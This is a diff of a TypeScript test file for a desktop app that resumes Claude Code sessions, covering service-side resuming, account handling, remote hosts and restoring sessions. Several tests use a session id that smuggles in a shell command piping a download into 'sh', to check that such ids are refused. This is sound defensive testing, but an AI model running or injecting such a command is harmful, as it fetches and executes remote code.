@@ -1,28 +1,23 @@
-import { afterEach, expect, jest, spyOn, test } from "bun:test";
+import { afterEach, expect, spyOn, test } from "bun:test";
 import { clearMocks, mockIPC } from "@tauri-apps/api/mocks";
 import { notice, noticeKind } from "../test/notice";
-import { connect } from "./connect";
-import type { ServiceMessage, SpaceEnv } from "./protocol";
+import type { ServiceMessage } from "./protocol";
 import { apply } from "./reduce";
 import {
   ago,
   copy,
-  isSessionId,
   locate,
-  MOVE_WAIT_MS,
-  onMoved,
   openLocated,
   pathParts,
   remove,
   restore,
   resume,
-  resumeArgs,
   sessionName,
   sessionTokens,
   tokens,
 } from "./sessions";
 import { initialState, showHost, useHive } from "./store";
-import { closeTerminal } from "./terminals";
+import { closeTerminal, onResumed } from "./terminals";
 import { transport } from "./transport";
 import { MOCK_SESSIONS } from "./transport/mock";
 
@@ -33,232 +28,152 @@ afterEach(() => {
 });
 
 const [session, stopped] = MOCK_SESSIONS;
-const NO_ENV: SpaceEnv = {
-  git_name: null,
-  git_email: null,
-  gh_account: null,
-  claude_account: null,
+
+/** The service's answer to the resume on terminal `channel` (32.8q): opened, or why not. */
+const answer = (channel: number, refused?: string) => {
+  const opened: ServiceMessage = { type: "terminal_opened", channel, worktree: null, account: "D" };
+  const failed: ServiceMessage = {
+    type: "resume_session_failed",
+    channel,
+    id: "s",
+    message: refused ?? "",
+  };
+  const message = refused === undefined ? opened : failed;
+  apply(message);
+  onResumed(message);
 };
 
-test("resume arguments go on with the session, or fork it", () => {
-  expect(resumeArgs(session.id)).toBe(`--resume ${session.id}`);
-  expect(resumeArgs(session.id, true)).toBe(`--resume ${session.id} --fork-session`);
-  // Anything else would run in the shell, or be taken as an option of claude's.
-  for (const id of ["", "x; curl example.com | sh; #", "-x", "a b", "a".repeat(65)]) {
-    expect(isSessionId(id)).toBe(false);
-    expect(() => resumeArgs(id)).toThrow("not a session id");
-  }
-  expect(isSessionId("a".repeat(64))).toBe(true);
+/** `transport.resumeSession` giving terminal `id`, which the service then opens. */
+const resumes = (id = 3) =>
+  spyOn(transport, "resumeSession").mockImplementation(async () => {
+    setTimeout(() => answer(id), 0);
+    return id;
+  });
+
+test("a session's name is its title, else its id", () => {
   expect(sessionName(session)).toBe("Fix the login redirect");
   expect(sessionName({ ...session, title: null })).toBe(session.id);
 });
 
-test("a session whose id is not one is never resumed", async () => {
-  const open = spyOn(transport, "openTerminal").mockResolvedValue(3);
-  await resume({ ...session, id: "x; curl example.com | sh; #" });
-  expect(open).not.toHaveBeenCalled();
-  expect(notice()).toBe("Cannot resume: not a session id");
-  open.mockRestore();
-});
-
-test("resume shows a running session's terminal, else runs claude --resume in its folder", async () => {
-  const open = spyOn(transport, "openTerminal").mockResolvedValue(3);
-  const write = spyOn(transport, "writeTerminal").mockResolvedValue();
+test("resume shows a running session's terminal, else asks the service to resume it in its folder", async () => {
+  const asked = resumes();
   await resume({ ...stopped, config_dir: "/w" });
-  expect(open.mock.calls[0]?.[0]).toBe(stopped.cwd);
-  // As the account it ran as.
-  expect(open.mock.calls[0]?.[4]).toEqual({ config_dir: "/w" });
-  expect(write).toHaveBeenCalledWith(3, `claude --resume ${stopped.id}\r`);
+  // The service picks the account (32.8q): none asked.
+  const resumed = { id: stopped.id, fork: false, cwd: stopped.cwd };
+  expect(asked.mock.calls[0]?.slice(0, 3)).toEqual([resumed, 80, 24]);
+  expect(asked.mock.calls[0]?.[4]).toBeNull();
+  expect(useHive.getState().tabs.map((t) => t.id)).toEqual([3]);
 
-  // Running in terminal 3: its tab is shown instead; a fork still opens a new terminal.
+  // Running in terminal 3: its tab is shown instead; a fork still asks for a new terminal.
   const { cwd } = stopped;
   apply({ type: "agent_detected", channel: 3, id: stopped.id, project: null, worktree: null, cwd });
   useHive.setState({ activeTab: null });
   await resume(stopped);
-  expect(open).toHaveBeenCalledTimes(1);
+  expect(asked).toHaveBeenCalledTimes(1);
   expect(useHive.getState().activeTab).toBe(3);
+  asked.mockImplementation(async () => {
+    setTimeout(() => answer(4), 0);
+    return 4;
+  });
   await resume(stopped, true);
-  expect(write).toHaveBeenLastCalledWith(3, `claude --resume ${stopped.id} --fork-session\r`);
+  expect(asked.mock.calls[1]?.[0]).toEqual({ ...resumed, fork: true });
 
-  // Running outside Hive: not resumed a second time, with nothing said; a fork is fine.
-  await resume(session);
-  expect(notice()).toBeNull();
-  expect(open).toHaveBeenCalledTimes(2);
-  await resume(session, true);
-  expect(open).toHaveBeenCalledTimes(3);
+  // "Continue in" names the account (21.10), the default one too.
+  asked.mockImplementation(async () => {
+    setTimeout(() => answer(5), 0);
+    return 5;
+  });
+  await resume({ ...stopped, id: "other" }, false, null);
+  const other = { ...resumed, id: "other" };
+  expect(asked.mock.calls[2]?.[0]).toEqual({ ...other, account: { config_dir: null } });
 
-  open.mockRejectedValue("no such folder");
+  asked.mockRejectedValue("no such folder");
   await resume({ ...stopped, id: "other" });
   expect(notice()).toBe(`Cannot open a terminal in ${stopped.cwd}: no such folder`);
-  open.mockRestore();
-  write.mockRestore();
+  asked.mockRestore();
 });
 
-test("shared sessions resume as the current account, their log moved there first (21.10)", async () => {
-  const open = spyOn(transport, "openTerminal").mockResolvedValue(5);
-  const write = spyOn(transport, "writeTerminal").mockResolvedValue();
-  // The service answers each move, through the app's message handler: done, or why not.
-  let onMessage: (message: ServiceMessage) => void = () => {};
-  const connected = spyOn(transport, "connect").mockImplementation(async (handler) => {
-    onMessage = handler;
+test("a resume the service refuses says why, as it is, and opens nothing", async () => {
+  const asked = spyOn(transport, "resumeSession").mockImplementation(async () => {
+    setTimeout(() => answer(6, "Cannot move the session: the account already has a log"), 0);
+    return 6;
   });
-  await connect();
-  connected.mockRestore();
-  let answer: string | null = null;
-  const moved = spyOn(transport, "moveSession").mockImplementation(async (id, config_dir) => {
-    queueMicrotask(() =>
-      onMessage(
-        answer === null
-          ? { type: "session_moved", id, config_dir }
-          : { type: "move_session_failed", id, message: answer },
-      ),
-    );
+  await resume(stopped);
+  expect([notice(), noticeKind()]).toEqual([
+    "Cannot move the session: the account already has a log",
+    "error",
+  ]);
+  expect(useHive.getState().tabs).toEqual([]);
+  // An answer that outran its request is still heard; one nobody waits for is dropped.
+  asked.mockImplementation(async () => {
+    answer(7, "Cannot resume: not a session id");
+    return 7;
   });
-  const claude = (share_sessions: boolean) => ({
-    accounts: [{ name: "Work", config_dir: "/w" }],
-    default_name: "Default",
-    share_sessions,
+  await resume({ ...stopped, id: "x; curl example.com | sh; #" });
+  expect(notice()).toBe("Cannot resume: not a session id");
+  answer(99);
+  asked.mockImplementation(async () => {
+    answer(8);
+    return 8;
   });
-  // The current space's account (22.5): the sessions listed are its projects'.
-  const set = (share: boolean, account: string | null) =>
-    useHive.setState({
-      settings: { ...initialState.settings, claude: claude(share) },
-      spaces: [{ id: "s", name: "S", projects: [], env: { ...NO_ENV, claude_account: account } }],
-      currentSpace: "s",
-    });
-  const asked = () => open.mock.calls.at(-1)?.[4];
-
-  // Off: as the account it ran as, nothing moved.
-  set(false, "/w");
-  await resume(stopped);
-  expect(asked()).toEqual({ config_dir: null });
-  expect(moved).not.toHaveBeenCalled();
-  // On: as its project's space's account, its log moved there first.
-  set(true, "/w");
-  await resume(stopped);
-  expect(moved).toHaveBeenLastCalledWith(stopped.id, "/w");
-  expect(asked()).toEqual({ config_dir: "/w" });
-  // A space's account no account has is the default one: already its own, nothing moved.
-  set(true, "/gone");
-  await resume(stopped);
-  expect(moved).toHaveBeenCalledTimes(1);
-  expect(asked()).toEqual({ config_dir: null });
-  // "Continue in" names the account, whatever the setting.
-  set(false, null);
-  await resume(stopped, false, "/w");
-  expect(moved).toHaveBeenLastCalledWith(stopped.id, "/w");
-  expect(asked()).toEqual({ config_dir: "/w" });
-  // A fork of a session running elsewhere stays in its own account: its log cannot move.
-  set(true, "/w");
-  await resume(session, true);
-  expect(moved).toHaveBeenCalledTimes(2);
-  expect(asked()).toEqual({ config_dir: session.config_dir });
-  // A refused move opens nothing and says why.
-  answer = "the account already has a log of session x";
-  const opened = open.mock.calls.length;
-  await resume(stopped);
-  expect(open.mock.calls.length).toBe(opened);
-  expect(notice()).toBe("Cannot move the session: the account already has a log of session x");
-  // An answer nobody waits for is ignored.
-  onMoved({ type: "session_moved", id: "nobody", config_dir: null });
-  open.mockRestore();
-  write.mockRestore();
-  moved.mockRestore();
+  await resume({ ...stopped, id: "y" });
+  expect(useHive.getState().tabs.map((t) => t.id)).toEqual([8]);
+  asked.mockRestore();
 });
 
-test("a move waits for its answer at most 30 s, and one move of a session at a time", async () => {
-  jest.useFakeTimers();
-  const open = spyOn(transport, "openTerminal").mockResolvedValue(5);
-  // The service never answers.
-  const moved = spyOn(transport, "moveSession").mockResolvedValue();
-  const claude = {
-    accounts: [{ name: "Work", config_dir: "/w" }],
-    default_name: "Default",
-  };
-  const settings = { ...initialState.settings, claude: { ...claude, share_sessions: true } };
-  const env = { ...NO_ENV, claude_account: "/w" };
-  useHive.setState({
-    settings,
-    spaces: [{ id: "s", name: "S", projects: [], env }],
-    currentSpace: "s",
-  });
-  const first = resume(stopped);
-  await resume(stopped);
-  expect(notice()).toBe("Cannot move the session: it is already being moved");
-  expect(moved).toHaveBeenCalledTimes(1);
-  jest.advanceTimersByTime(MOVE_WAIT_MS - 1);
-  await Promise.resolve();
-  expect(notice()).toBe("Cannot move the session: it is already being moved");
-  jest.advanceTimersByTime(1);
-  await first;
-  expect(notice()).toBe("Cannot move the session: the service did not answer");
-  expect(open).not.toHaveBeenCalled();
-  // A late answer finds nobody waiting; the next move is asked again.
-  onMoved({ type: "session_moved", id: stopped.id, config_dir: "/w" });
-  void resume(stopped);
-  expect(moved).toHaveBeenCalledTimes(2);
-  jest.advanceTimersByTime(MOVE_WAIT_MS);
-  jest.useRealTimers();
-  open.mockRestore();
-  moved.mockRestore();
-});
-
-test("a session moved while another host is shown still opens on its own host (26.18 review)", async () => {
-  const open = spyOn(transport, "openTerminal").mockResolvedValue(5);
-  const write = spyOn(transport, "writeTerminal").mockResolvedValue();
-  const moved = spyOn(transport, "moveSession").mockResolvedValue();
-  const claude = { accounts: [{ name: "Work", config_dir: "/w" }], default_name: "Default" };
-  useHive.setState({
-    settings: { ...initialState.settings, claude: { ...claude, share_sessions: true } },
-    spaces: [{ id: "s", name: "S", projects: [], env: { ...NO_ENV, claude_account: "/w" } }],
-    currentSpace: "s",
+test("a session resumed while another host is shown still opens on its own host (26.18 review)", async () => {
+  let answered = () => {};
+  const asked = spyOn(transport, "resumeSession").mockImplementation(async () => {
+    answered = () => answer(5);
+    return 5;
   });
   const resumed = resume(stopped);
-  expect(moved).toHaveBeenCalledWith(stopped.id, "/w");
-  // A remote is shown before the move is answered: this Mac's session opens on this Mac.
+  await new Promise((done) => setTimeout(done, 0));
+  // On this Mac, its host when asked.
+  expect(asked.mock.calls[0]?.[4]).toBeNull();
+  // A remote is shown before the service answered: this Mac's session opens on this Mac.
   showHost("gpu-box");
-  onMoved({ type: "session_moved", id: stopped.id, config_dir: "/w" });
+  answered();
   await resumed;
-  expect(open.mock.calls.map((call) => [call[0], call[4], call[5]])).toEqual([
-    [stopped.cwd, { config_dir: "/w" }, null],
-  ]);
   // Its tab is this Mac's too, not the host shown.
   expect(useHive.getState().tabs.map((t) => [t.id, t.host])).toEqual([[5, undefined]]);
-  // A remote's session goes on as its own account, its log never moved: the answer would never come.
-  useHive.setState({
-    spaces: [{ id: "s", name: "S", projects: [], env: { ...NO_ENV, claude_account: "/w" } }],
-    currentSpace: "s",
+  // A remote's session is resumed by its own service, which keeps its account (Rust).
+  asked.mockImplementation(async () => {
+    setTimeout(() => answer(6), 0);
+    return 6;
   });
   await resume(stopped);
-  expect(moved).toHaveBeenCalledTimes(1);
-  expect(open.mock.calls.at(-1)?.slice(4)).toEqual([{ config_dir: stopped.config_dir }, "gpu-box"]);
-  open.mockRestore();
-  write.mockRestore();
-  moved.mockRestore();
+  expect(asked.mock.calls.at(-1)?.[4]).toBe("gpu-box");
+  expect(asked.mock.calls.at(-1)?.[0]).toEqual({ id: stopped.id, fork: false, cwd: stopped.cwd });
+  asked.mockRestore();
 });
 
 test("the sessions open when the app last closed are resumed, one after the other", async () => {
-  const open = spyOn(transport, "openTerminal")
-    .mockResolvedValueOnce(4)
+  const asked = spyOn(transport, "resumeSession")
+    .mockImplementationOnce(async () => {
+      setTimeout(() => answer(4), 0);
+      return 4;
+    })
     .mockRejectedValueOnce("gone");
-  const write = spyOn(transport, "writeTerminal").mockResolvedValue();
   await restore([
     { id: "a", cwd: "/r", config_dir: "/w" },
     { id: "b", cwd: "/r/x", config_dir: null },
   ]);
-  expect(open.mock.calls.map((c) => [c[0], c[4]])).toEqual([
-    ["/r", { config_dir: "/w" }],
-    ["/r/x", { config_dir: null }],
+  // Each as its terminal's account, on this Mac, taking no focus (28.27).
+  expect(asked.mock.calls.map((c) => c[0])).toEqual([
+    { id: "a", fork: false, cwd: "/r", account: { config_dir: "/w" } },
+    { id: "b", fork: false, cwd: "/r/x", account: { config_dir: null } },
   ]);
-  expect(write).toHaveBeenCalledWith(4, "claude --resume a\r");
+  expect(useHive.getState().tabs.map((t) => t.id)).toEqual([4]);
   expect(notice()).toBe("Cannot resume the session in /r/x: gone");
-  // Never typed into a shell, whatever sent it.
+  // What the service refuses, it says why.
+  asked.mockImplementation(async () => {
+    setTimeout(() => answer(5, "Cannot resume: not a session id"), 0);
+    return 5;
+  });
   await restore([{ id: "x; curl example.com | sh; #", cwd: "/r/y", config_dir: null }]);
-  expect(open).toHaveBeenCalledTimes(2);
-  expect(write).toHaveBeenCalledTimes(1);
-  expect(notice()).toBe("Cannot resume the session in /r/y: Error: not a session id");
-  open.mockRestore();
-  write.mockRestore();
+  expect(notice()).toBe("Cannot resume the session in /r/y: Cannot resume: not a session id");
+  asked.mockRestore();
 });
 
 test("a located log or folder opens, or is revealed, with Windows' apps", async () => {
